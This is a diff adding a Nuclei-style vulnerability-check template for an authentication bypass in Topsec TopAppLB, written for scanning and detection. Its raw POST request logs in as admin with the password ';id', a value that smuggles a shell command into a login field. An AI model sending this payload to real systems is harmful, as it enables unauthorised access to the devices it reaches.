@@ -1,0 +1,40 @@
+id: topsec-topapplb-auth-bypass
+name: Topsec TopAppLB - Authentication Bypass
+author: SleepingBag945
+severity: high
+description: Topsec TopAppLB is vulnerable to authetication bypass .Enter any account on the login page, the password is `;id`.
+tags:
+- topsec
+- topapplb
+- auth-bypass
+- vuln
+- nuclei
+references:
+- https://github.com/cqr-cryeye-forks/goby-pocs/blob/main/Topsec-TopAppLB-Any-account-Login.json
+info:
+  imported-from: nuclei
+requests:
+- raw:
+  - 'POST /login_check.php  HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    userName=admin&password=%3Bid'
+  - 'GET / HTTP/1.1
+
+    Host: {{Host}}
+
+
+    '
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code_1 == 302 && status_code_2 == 200
+    - contains(body_2,"var IsHeadMin ")
+    - contains(header_1,"redirect.php") && !contains(tolower(header_1), "error=1")
